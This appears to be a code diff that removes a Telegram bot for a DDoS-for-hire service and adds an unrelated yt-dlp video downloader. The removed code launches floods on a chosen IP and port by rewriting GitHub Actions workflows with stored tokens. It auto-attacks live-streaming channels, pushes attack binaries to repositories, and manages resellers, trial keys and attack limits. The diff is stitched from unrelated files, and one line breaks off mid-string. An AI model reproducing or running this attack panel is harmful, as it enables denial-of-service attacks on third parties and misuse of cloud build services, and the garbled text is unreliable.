-            await update.message.reply_text("❌ Invalid value. Send a number:")
-    
-    elif step == "set_refbonus_custom":
-        try:
-            bonus = int(text.strip())
-            set_setting('referral_bonus_days', str(bonus))
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **REFERRAL BONUS UPDATED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"New bonus: {bonus} days",
-                reply_markup=reply_markup
-            )
-            log_activity(user_id, "set_referral_bonus", f"Set to {bonus} days")
-        except ValueError:
-            await update.message.reply_text("❌ Invalid value. Send a number:")
 
-async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query
-    await query.answer()
-    user_id = query.from_user.id
-    data = query.data
-    
-    if data == "cancel_operation":
-        if user_id in temp_data:
-            del temp_data[user_id]
-        reply_markup = get_main_keyboard(user_id)
-        await query.message.edit_text("❌ **OPERATION CANCELLED**")
-        await query.message.reply_text("Use buttons to continue:", reply_markup=reply_markup)
-        return
-    
-    elif data == "auto_add_new":
-        temp_data[user_id] = {"step": "auto_channel_input"}
-        reply_markup = get_cancel_keyboard()
-        await query.message.edit_text(
-            "☠️ **AUTO ATTACK - SETUP**\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "📺 Send channel username:\n\n"
-            "Example: `@channelname`",
-            reply_markup=reply_markup
-        )
-    
-    elif data.startswith("auto_remove_"):
-        target_id = int(data.split("_")[2])
-        disable_auto_target(target_id)
-        reply_markup = get_main_keyboard(user_id)
-        await query.message.edit_text("✅ Target removed")
-        await query.message.reply_text("Use buttons:", reply_markup=reply_markup)
-    
-    elif data.startswith("auto_stop_"):
-        if data == "auto_stop_all":
-            disable_all_user_auto_targets(user_id)
-            reply_markup = get_main_keyboard(user_id)
-            await query.message.edit_text(
-                "✅ **ALL AUTO ATTACKS STOPPED**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                "All your auto-attack targets have been disabled."
-            )
-            await query.message.reply_text("Use buttons:", reply_markup=reply_markup)
-            log_activity(user_id, "stop_all_auto_attacks", "Stopped all auto attacks")
-        else:
-            target_id = int(data.split("_")[2])
-            disable_auto_target(target_id)
-            reply_markup = get_main_keyboard(user_id)
-            await query.message.edit_text(
-                "✅ **AUTO ATTACK STOPPED**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                f"Target #{target_id} has been disabled."
-            )
-            await query.message.reply_text("Use buttons:", reply_markup=reply_markup)
-            log_activity(user_id, "stop_auto_attack", f"Stopped auto attack target {target_id}")
-    
-    elif data.startswith("auto_dur_"):
-        val = data.split("_")[2]
-        if val == "custom":
-            temp_data[user_id]["step"] = "auto_duration_custom"
-            await query.message.edit_text("Send custom duration in seconds:")
-            return
-        temp_data[user_id]["duration"] = int(val)
-        temp_data[user_id]["step"] = "auto_method"
-        await query.message.delete()
-        await auto_method_select(update, context, user_id)
-    
-    elif data.startswith("auto_method_"):
-        val = data.split("_")[2]
-        if val == "all":
-            methods = ",".join(ATTACK_METHODS)
-        else:
-            methods = ATTACK_METHODS[int(val)]
-        
-        channel_username = temp_data[user_id]["channel_username"]
-        duration = temp_data[user_id]["duration"]
-        
-        add_auto_target(user_id, channel_username, methods, duration)
-        del temp_data[user_id]
-        
-        reply_markup = get_main_keyboard(user_id)
-        await query.message.edit_text(
-            f"✅ **AUTO ATTACK CONFIGURED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"📺 Channel: `{channel_username}`\n"
-            f"⚡ Methods: {methods}\n"
-            f"⏱️ Duration: {duration}s\n\n"
-            f"Bot will auto-attack when live stream starts."
-        )
-        await query.message.reply_text("Use buttons:", reply_markup=reply_markup)
-    
-    elif data.startswith("duration_"):
-        duration = int(data.split("_")[1])
-        if user_id not in temp_data:
-            await query.message.edit_text("❌ **SESSION EXPIRED**")
-            return
-        temp_data[user_id]["duration"] = duration
-        temp_data[user_id]["step"] = "attack_method"
-        keyboard = []
-        for i in range(0, len(ATTACK_METHODS), 2):
-            row = []
-            row.append(InlineKeyboardButton(ATTACK_METHODS[i], callback_data=f"method_{i}"))
-            if i + 1 < len(ATTACK_METHODS):
-                row.append(InlineKeyboardButton(ATTACK_METHODS[i + 1], callback_data=f"method_{i+1}"))
-            keyboard.append(row)
-        keyboard.append([InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")])
-        reply_markup = InlineKeyboardMarkup(keyboard)
-        await query.message.edit_text(
-            f"🎯 **LAUNCH ATTACK - STEP 4/4**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"✅ IP: `{temp_data[user_id]['ip']}`\n"
-            f"✅ Port: `{temp_data[user_id]['port']}`\n"
-            f"✅ Duration: `{duration}s`\n\n"
-            f"Select attack method:",
-            reply_markup=reply_markup
-        )
-    
-    elif data.startswith("method_"):
-        method_idx = int(data.split("_")[1])
-        method = ATTACK_METHODS[method_idx]
-        if user_id not in temp_data:
-            await query.message.edit_text("❌ **SESSION EXPIRED**")
-            return
-        ip = temp_data[user_id]["ip"]
-        port = temp_data[user_id]["port"]
-        duration = temp_data[user_id]["duration"]
-        del temp_data[user_id]
-        await query.message.edit_text("🔄 **STARTING ATTACK...**")
-        attack_id = f"atk_{user_id}_{int(time.time())}"
-        start_attack(attack_id, ip, port, duration, user_id, method)
-        tokens = get_all_tokens()
-        success_count = 0
-        for token in tokens:
-            token_id = token[0]
-            token_str = token[1]
-            repo = token[3]
-            if update_yml_file(token_str, repo, ip, port, duration, method):
-                success_count += 1
-                increment_token_usage(token_id)
-        reply_markup = get_main_keyboard(user_id)
-        await query.message.edit_text(
-            f"🎯 **ATTACK STARTED!**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"🆔 Attack ID: `{attack_id}`\n"
-            f"🌐 Target: `{ip}:{port}`\n"
-            f"⏱️ Duration: `{duration}s`\n"
-            f"⚡ Method: {method}\n"
-            f"🖥️ Servers: `{success_count}`"
-        )
-        await query.message.reply_text("Use buttons to continue:", reply_markup=reply_markup)
-        log_activity(user_id, "start_attack", f"Attack {attack_id} on {ip}:{port}")
-        def auto_finish():
-            time.sleep(duration)
-            finish_attack(attack_id, 100, success_count)
-        threading.Thread(target=auto_finish, daemon=True).start()
-    
-    elif data.startswith("stop_attack_"):
-        attack_id = data.replace("stop_attack_", "")
-        if attack_id in current_attacks:
-            tokens = get_all_tokens()
-            total_stopped = 0
-            for token in tokens:
-                token_str = token[1]
-                repo = token[3]
-                stopped = instant_stop_all_jobs(token_str, repo)
-                total_stopped += stopped
-            stop_attack(attack_id)
-            await query.message.edit_text(
-                f"🛑 **ATTACK STOPPED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"🆔 Attack ID: `{attack_id}`\n"
-                f"✅ Workflows cancelled: {total_stopped}"
-            )
-            log_activity(user_id, "stop_attack", f"Stopped attack {attack_id}")
-        else:
-            await query.message.edit_text("❌ **ATTACK NOT FOUND**")
-    
-    elif data == "stop_all_attacks":
-        tokens = get_all_tokens()
-        total_stopped = 0
-        for token in tokens:
-            token_str = token[1]
-            repo = token[3]
-            stopped = instant_stop_all_jobs(token_str, repo)
-            total_stopped += stopped
-        for attack_id in list(current_attacks.keys()):
-            stop_attack(attack_id)
-        await query.message.edit_text(
-            f"🛑 **ALL ATTACKS STOPPED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"✅ Workflows cancelled: {total_stopped}"
-        )
-        log_activity(user_id, "stop_all_attacks", f"Stopped all attacks")
-    
-    elif data.startswith("days_"):
-        days_str = data.split("_")[1]
-        if user_id not in temp_data:
-            await query.message.edit_text("❌ **SESSION EXPIRED**")
-            return
-        new_user_id = temp_data[user_id]["new_user_id"]
-        if days_str == "custom":
-            temp_data[user_id]["step"] = "add_user_custom_days"
-            await query.message.edit_text(
-                f"➕ **ADD USER - CUSTOM DAYS**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ User ID: `{new_user_id}`\n\n"
-                f"Send number of days:\n\nExample: `15` or `60`"
-            )
-            return
-        days = int(days_str)
-        del temp_data[user_id]
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('DELETE FROM pending_users WHERE user_id = ?', (new_user_id,))
-        if days == 0:
-            expiry = "LIFETIME"
-        else:
-            expiry = str(time.time() + (days * 24 * 60 * 60))
-        ref_code = generate_referral_code()
-        cursor.execute('''
-            INSERT OR REPLACE INTO users (user_id, username, role, expiry, added_by, added_date, referral_code)
-            VALUES (?, ?, ?, ?, ?, ?, ?)
-        ''', (new_user_id, f"user_{new_user_id}", "user", expiry, user_id, 
-              datetime.now().strftime("%Y-%m-%d %H:%M:%S"), ref_code))
-        conn.commit()
-        conn.close()
-        reply_markup = get_main_keyboard(user_id)
-        duration_text = "Lifetime" if days == 0 else f"{days} days"
-        await query.message.edit_text(
-            f"✅ **USER ADDED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"User ID: `{new_user_id}`\n"
-            f"Duration: {duration_text}"
-        )
-        await query.message.reply_text("Use buttons to continue:", reply_markup=reply_markup)
-        log_activity(user_id, "add_user", f"Added user {new_user_id} for {duration_text}")
+
+def _outputs(workdir):
+    bad = (".part", ".ytdl", ".temp", ".txt", ".json", ".vtt", ".srt", ".webp", ".jpg", ".png")
+    files = [os.path.join(workdir, f) for f in os.listdir(workdir)
+             if os.path.isfile(os.path.join(workdir, f)) and not f.endswith(bad)]
+    return sorted(files, key=lambda p: -os.path.getsize(p))
+
+
+def _format_for(audio, height):
+    if audio:
+        return "bestaudio[ext=m4a]/bestaudio/best"
+    if FFMPEG:
+        cap = f"[height<={height}]" if height else ""
+        return (f"bv*{cap}[vcodec^=avc1]+ba[ext=m4a]/bv*{cap}[ext=mp4]+ba[ext=m4a]/b{cap}[ext=mp4]/"
+                f"bv*{cap}+ba/b{cap}/b")
+    cap = f"[height<={height}]" if height else ""
+    return f"b{cap}[ext=mp4]/b{cap}/b[ext=mp4]/b"
+
+
+def _common_opts(workdir, prog):
+    def hook(d):
+        if d.get("status") == "downloading":
+            tot = d.get("total_bytes") or d.get("total_bytes_estimate") or 0
+            done = d.get("downloaded_bytes") or 0
+            prog["pct"] = (done * 100 / tot) if tot else None
+            prog["speed"] = d.get("speed")
+            prog["eta"] = d.get("eta")
+            prog["stage"] = "downloading"
+        elif d.get("status") == "finished":
+            prog["stage"] = "processing"
+
+    o = {
+        "outtmpl": os.path.join(workdir, "%(id)s.%(ext)s"),
+        "quiet": True, "no_warnings": True, "noprogress": True, "noplaylist": True,
+        "merge_output_format": "mp4",
+        "max_filesize": MAX_UPLOAD_BYTES,
+        "geo_bypass": True, "retries": 5, "fragment_retries": 10, "extractor_retries": 3,
+        "socket_timeout": 30, "nocheckcertificate": True, "concurrent_fragment_downloads": 4,
+        "progress_hooks": [hook],
+    }
+    if PROXY_URL:
+        o["proxy"] = PROXY_URL
+    ck = active_cookies()
+    if ck:
         try:
-            await context.bot.send_message(
-                chat_id=new_user_id,
-                text=f"✅ **ACCESS APPROVED!**\n━━━━━━━━━━━━━━━━━━━━\nYour access has been approved for {duration_text}."
-            )
-        except:
+            dst = os.path.join(workdir, "cookies.txt")     # প্রতি ডাউনলোডে আলাদা কপি — একসাথে চললে ফাইল নষ্ট হবে না
+            if not os.path.isfile(dst):
+                shutil.copyfile(ck, dst)
+            o["cookiefile"] = dst
+        except OSError:
             pass
-    
-    elif data.startswith("cooldown_"):
-        value = data.split("_")[1]
-        if value == "custom":
-            temp_data[user_id] = {"step": "set_cooldown_custom"}
-            await query.message.edit_text(
-                "⏱️ **SET CUSTOM COOLDOWN**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                "Send cooldown duration in seconds:\n\nExample: `45`"
-            )
-            return
-        cooldown = int(value)
-        set_setting('cooldown_duration', str(cooldown))
-        await query.message.edit_text(
-            f"✅ **COOLDOWN UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New cooldown: {cooldown}s"
-        )
-        log_activity(user_id, "set_cooldown", f"Set to {cooldown}s")
-    
-    elif data.startswith("maxattacks_"):
-        value = data.split("_")[1]
-        if value == "custom":
-            temp_data[user_id] = {"step": "set_maxattacks_custom"}
-            await query.message.edit_text(
-                "🎯 **SET CUSTOM MAX ATTACKS**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                "Send max attacks per user:\n\nExample: `75`"
-            )
-            return
-        max_attacks = int(value)
-        set_setting('max_attacks', str(max_attacks))
-        display = "Unlimited" if max_attacks >= 999999 else str(max_attacks)
-        await query.message.edit_text(
-            f"✅ **MAX ATTACKS UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New limit: {display}"
-        )
-        log_activity(user_id, "set_max_attacks", f"Set to {max_attacks}")
-    
-    elif data.startswith("concurrent_"):
-        value = data.split("_")[1]
-        if value == "custom":
-            temp_data[user_id] = {"step": "set_concurrent_custom"}
-            await query.message.edit_text(
-                "🚀 **SET CUSTOM MAX CONCURRENT**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                "Send max concurrent attacks:\n\nExample: `7`"
-            )
-            return
-        concurrent = int(value)
-        set_setting('max_concurrent_attacks', str(concurrent))
-        await query.message.edit_text(
-            f"✅ **MAX CONCURRENT UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New limit: {concurrent}"
-        )
-        log_activity(user_id, "set_max_concurrent", f"Set to {concurrent}")
-    
-    elif data.startswith("autoban_"):
-        value = data.split("_")[1]
-        if value == "custom":
-            temp_data[user_id] = {"step": "set_autoban_custom"}
-            await query.message.edit_text(
-                "🚫 **SET CUSTOM AUTO-BAN THRESHOLD**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                "Send failed attacks before auto-ban:\n\nExample: `7`"
-            )
-            return
-        threshold = int(value)
-        set_setting('auto_ban_threshold', str(threshold))
-        display = "Disabled" if threshold >= 999999 else str(threshold)
-        await query.message.edit_text(
-            f"✅ **AUTO-BAN THRESHOLD UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New threshold: {display}"
-        )
-        log_activity(user_id, "set_auto_ban", f"Set to {threshold}")
-    
-    elif data.startswith("ratelimit_"):
-        value = int(data.split("_")[1])
-        set_setting('rate_limit_seconds', str(value))
-        await query.message.edit_text(
-            f"✅ **RATE LIMIT UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New rate limit: {value}s"
-        )
-        log_activity(user_id, "set_rate_limit", f"Set to {value}s")
-    
-    elif data.startswith("refbonus_"):
-        value = data.split("_")[1]
-        if value == "custom":
-            temp_data[user_id] = {"step": "set_refbonus_custom"}
-            await query.message.edit_text(
-                "🎁 **SET CUSTOM REFERRAL BONUS**\n"
-                "━━━━━━━━━━━━━━━━━━━━\n"
-                "Send bonus days per referral:\n\nExample: `5`"
-            )
-            return
-        bonus = int(value)
-        set_setting('referral_bonus_days', str(bonus))
-        await query.message.edit_text(
-            f"✅ **REFERRAL BONUS UPDATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"New bonus: {bonus} days per referral"
-        )
-        log_activity(user_id, "set_referral_bonus", f"Set to {bonus} days")
-    
-    elif data.startswith("owner_role_"):
-        role = data.replace("owner_role_", "")
-        if user_id not in temp_data:
-            await query.message.edit_text("❌ **SESSION EXPIRED**")
-            return
-        temp_data[user_id]["owner_role"] = role
-        temp_data[user_id]["step"] = "add_owner_username"
-        await query.message.edit_text(
-            f"👑 **ADD OWNER - STEP 3/3**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"✅ User ID: `{temp_data[user_id]['owner_id']}`\n"
-            f"✅ Role: {role}\n\n"
-            f"Send username:\n\nExample: `john`"
-        )
-    
-    elif data.startswith("trial_"):
-        hours = int(data.split("_")[1])
-        key = f"TRL-{''.join(random.choices(string.ascii_uppercase + string.digits, k=12))}"
-        expiry = time.time() + (hours * 3600)
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('''
-            INSERT INTO trial_keys (key, hours, expiry, created_at, created_by)
-            VALUES (?, ?, ?, ?, ?)
-        ''', (key, hours, expiry, time.time(), user_id))
-        conn.commit()
-        conn.close()
-        await query.message.edit_text(
-            f"🔑 **TRIAL KEY GENERATED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"Key: `{key}`\n"
-            f"Duration: {hours} hours\n\n"
-            f"Users can redeem with:\n`/redeem {key}`"
-        )
-        log_activity(user_id, "generate_trial", f"Generated {hours}h trial key")
+    if JS_RUNTIME:
+        o["js_runtimes"] = {JS_RUNTIME: {"path": JS_PATH}}
+    if not HAS_EJS_PKG:
+        o["remote_components"] = ["ejs:github"]
+    return o
 
-async def broadcast_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "broadcast_message"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "📢 **BROADCAST MESSAGE**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the message to broadcast to all users:",
-        reply_markup=reply_markup
-    )
 
-async def upload_binary_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "binary_upload"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "📤 **UPLOAD BINARY**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the binary file to upload to all repositories:",
-        reply_markup=reply_markup
-    )
+def _ydl(opts):
+    try:
+        return yt_dlp.YoutubeDL(opts)
+    except Exception:
+        o = {k: v for k, v in opts.items() if k not in ("js_runtimes", "remote_components")}
+        return yt_dlp.YoutubeDL(o)
 
-async def add_owner_start(update: Update, user_id):
-    if not is_primary_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED - Primary owner only")
-        return
-    temp_data[user_id] = {"step": "add_owner_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "👑 **ADD OWNER - STEP 1/3**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to make owner:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
 
-async def remove_owner_start(update: Update, user_id):
-    if not is_primary_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED - Primary owner only")
-        return
-    temp_data[user_id] = {"step": "remove_owner_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "🗑️ **REMOVE OWNER**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to remove from owners:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
+def _strategies(platform):
+    st = [{"label": "default", "extra": {}}]
+    if platform == "youtube":
+        for c in YT_CLIENT_SETS:
+            st.append({"label": "+".join(c), "extra": {"extractor_args": {"youtube": {"player_client": c}}}})
+    else:
+        st.append({"label": "mobile-ua", "extra": {"http_headers": {"User-Agent": MOBILE_UA}}})
+    if active_cookies():
+        st.append({"label": "no-cookies", "extra": {"cookiefile": None}})
+    return st
 
-async def add_reseller_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "add_reseller_id"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "💰 **ADD RESELLER - STEP 1/2**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "Send the user ID to make reseller:\n\n"
-        "Example: `123456789`",
-        reply_markup=reply_markup
-    )
 
-async def show_resellers_list(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id, username, total_attacks FROM users WHERE role = "reseller"')
-    resellers = cursor.fetchall()
-    conn.close()
-    if not resellers:
-        await update.message.reply_text("📭 **NO RESELLERS FOUND**")
-        return
-    message = "💰 **RESELLERS LIST**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for uid, uname, attacks in resellers:
-        message += f"• `{uid}` - @{uname}\n  Attacks: {attacks}\n\n"
-    await update.message.reply_text(message)
+def _ladder(platform, audio):
+    if audio:
+        return [None]
+    if platform == "youtube":
+        return [1080, 720, 480, 360, 240]
+    return [None, 720, 480, 360, 240]
 
-async def show_owners_list(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id, username, role FROM users WHERE role LIKE "%owner%"')
-    owners = cursor.fetchall()
-    conn.close()
-    if not owners:
-        await update.message.reply_text("📭 **NO OWNERS FOUND**")
-        return
-    message = "👑 **OWNERS LIST**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for uid, uname, role in owners:
-        role_icon = "👑" if role == "primary_owner" else "🔱" if role == "owner" else "⚜️"
-        message += f"{role_icon} `{uid}` - @{uname} ({role})\n"
-    await update.message.reply_text(message)
 
-async def restore_database_start(update: Update, user_id):
-    if not is_primary_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED - Primary owner only")
-        return
-    temp_data[user_id] = {"step": "restore_database"}
-    reply_markup = get_cancel_keyboard()
-    await update.message.reply_text(
-        "♻️ **RESTORE DATABASE**\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        "⚠️ **WARNING:** This will overwrite current database!\n\n"
-        "Send the backup database file (.db file):",
-        reply_markup=reply_markup
-    )
+def _first_entry(info):
+    if info and info.get("entries"):
+        for en in info["entries"]:
+            if en:
+                return en
+    return info or {}
 
-async def set_cooldown_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    keyboard = [
-        [InlineKeyboardButton("10s", callback_data="cooldown_10"),
-         InlineKeyboardButton("20s", callback_data="cooldown_20"),
-         InlineKeyboardButton("30s", callback_data="cooldown_30")],
-        [InlineKeyboardButton("40s", callback_data="cooldown_40"),
-         InlineKeyboardButton("60s", callback_data="cooldown_60"),
-         InlineKeyboardButton("120s", callback_data="cooldown_120")],
-        [InlineKeyboardButton("Custom", callback_data="cooldown_custom"),
-         InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    current = get_setting('cooldown_duration', '40')
-    await update.message.reply_text(
-        f"⏱️ **SET COOLDOWN**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"Current: {current}s\n\n"
-        f"Select new cooldown duration:",
-        reply_markup=reply_markup
-    )
 
-async def set_max_attacks_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    keyboard = [
-        [InlineKeyboardButton("10", callback_data="maxattacks_10"),
-         InlineKeyboardButton("25", callback_data="maxattacks_25"),
-         InlineKeyboardButton("50", callback_data="maxattacks_50")],
-        [InlineKeyboardButton("100", callback_data="maxattacks_100"),
-         InlineKeyboardButton("Unlimited", callback_data="maxattacks_999999")],
-        [InlineKeyboardButton("Custom", callback_data="maxattacks_custom"),
-         InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    current = get_setting('max_attacks', '40')
-    await update.message.reply_text(
-        f"🎯 **SET MAX ATTACKS**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"Current: {current}\n\n"
-        f"Select new maximum attacks per user:",
-        reply_markup=reply_markup
-    )
-
-async def set_max_concurrent_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    keyboard = [
-        [InlineKeyboardButton("1", callback_data="concurrent_1"),
-         InlineKeyboardButton("2", callback_data="concurrent_2"),
-         InlineKeyboardButton("3", callback_data="concurrent_3")],
-        [InlineKeyboardButton("5", callback_data="concurrent_5"),
-         InlineKeyboardButton("10", callback_data="concurrent_10")],
-        [InlineKeyboardButton("Custom", callback_data="concurrent_custom"),
-         InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    current = get_setting('max_concurrent_attacks', '3')
-    await update.message.reply_text(
-        f"🚀 **SET MAX CONCURRENT ATTACKS**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"Current: {current}\n\n"
-        f"Select new maximum concurrent attacks:",
-        reply_markup=reply_markup
-    )
-
-async def set_auto_ban_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    keyboard = [
-        [InlineKeyboardButton("3", callback_data="autoban_3"),
-         InlineKeyboardButton("5", callback_data="autoban_5"),
-         InlineKeyboardButton("10", callback_data="autoban_10")],
-        [InlineKeyboardButton("Disabled", callback_data="autoban_999999")],
-        [InlineKeyboardButton("Custom", callback_data="autoban_custom"),
-         InlineKeyboardButton("❌ Cancel", callback_data="cancel_operation")]
-    ]
-    reply_markup = InlineKeyboardMarkup(keyboard)
-    current = get_setting('auto_ban_threshold', '5')
-    await update.message.reply_text(
-        f"🚫 **SET AUTO-BAN THRESHOLD**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"Current: {current}\n\n"
-        f"Select failed attacks before auto-ban:",
-        reply_markup=reply_markup
-    )
-
-async def set_welcome_message_start(update: Update, user_id):
-    if not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    temp_data[user_id] = {"step": "set_welcome_message"}
-    reply_markup = get_cancel_keyboard()
-    current = get_setting('welcome_message', 'Welcome to the Bot! 🚀')
-    await update.message.reply_text(
-        f"(token_str)
-            user = g.get_user()
-            _ = user.login
-            update_token_health(token_id, 100)
-        except:
-            cursor.execute('UPDATE tokens SET status = "inactive", health_score = 0 WHERE id = ?', (token_id,))
-            rotated += 1
-    conn.commit()
-    conn.close()
-    await update.message.reply_text(
-        f"✅ **AUTO-ROTATE COMPLETED**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🔄 Rotated (deactivated): {rotated}\n"
-        f"✅ Healthy: {len(tokens) - rotated}"
-    )
-    log_activity(user_id, "auto_rotate_tokens", f"Rotated {rotated} expired tokens")
-
-async def set_token_priority_start(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    tokens = get_all_tokens()
-    if not tokens:
-        await update.message.reply_text("📭 **NO TOKENS FOUND**")
-        return
-    temp_data[user_id] = {"step": "set_priority_token_id"}
-    reply_markup = get_cancel_keyboard()
-    message = "⭐ **SET TOKEN PRIORITY - STEP 1/2**\n━━━━━━━━━━━━━━━━━━━━\n\n"
-    for i, token in enumerate(tokens, 1):
-        username = token[2]
-        priority = token[9]
-        message += f"{i}. {username} (Priority: {priority})\n"
-    message += f"\nSend token number (1-{len(tokens)}):"
-    await update.message.reply_text(message, reply_markup=reply_markup)
-
-async def remove_expired_tokens_handler(update: Update, user_id):
-    if not is_owner(user_id):
-        await update.message.reply_text("⚠️ ACCESS DENIED")
-        return
-    await update.message.reply_text("🧹 **REMOVING EXPIRED TOKENS...**")
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT id, token, username FROM tokens WHERE status = "active"')
-    tokens = cursor.fetchall()
-    removed = 0
-    for token_id, token_str, username in tokens:
+def blocking_download(url, platform, workdir, audio, prog):
+    """থ্রেডে চলে। একাধিক কৌশল (YouTube-এ ৬টা client, অন্যদের mobile-UA, cookies ছাড়া) ক্রমান্বয়ে চেষ্টা করে।
+    ফাইল বড় হলে নিজে থেকেই কম কোয়ালিটিতে নামে। Returns dict(files, info, height, method)."""
+    strategies = _strategies(platform)
+    errors = []
+    too_big_info = None
+    for si, strat in enumerate(strategies, 1):
+        prog["attempt"] = (si, len(strategies), strat["label"])
+        size_blocked = False
         try:
-            g = Github(token_str)
-            user = g.get_user()
-            _ = user.login
-        except:
-            cursor.execute('DELETE FROM tokens WHERE id = ?', (token_id,))
-            removed += 1
-    conn.commit()
-    conn.close()
-    await update.message.reply_text(
-        f"✅ **CLEANUP COMPLETED**\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"🗑️ Removed: {removed}\n"
-        f"✅ Remaining: {len(tokens) - removed}"
-    )
-    log_activity(user_id, "remove_expired_tokens", f"Removed {removed} expired tokens")
-
-async def handle_file(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    if user_id not in temp_data:
-        return
-    step = temp_data[user_id].get("step")
-    
-    if step == "binary_upload":
-        await update.message.reply_text("📥 **DOWNLOADING BINARY...**")
-        try:
-            file = await update.message.document.get_file()
-            file_path = f"temp_binary_{user_id}.bin"
-            await file.download_to_drive(file_path)
-            with open(file_path, 'rb') as f:
-                binary_content = f.read()
-            save_binary_file(binary_content)
-            tokens = get_all_tokens()
-            success = 0
-            for token in tokens:
-                token_str = token[1]
-                repo = token[3]
-                result, msg = upload_binary_to_repo(token_str, repo, binary_content)
-                if result:
-                    success += 1
-            os.remove(file_path)
-            del temp_data[user_id]
-            reply_markup = get_main_keyboard(user_id)
-            await update.message.reply_text(
-                f"✅ **BINARY UPLOADED**\n"
-                f"━━━━━━━━━━━━━━━━━━━━\n"
-                f"✅ Successful: {success}\n"
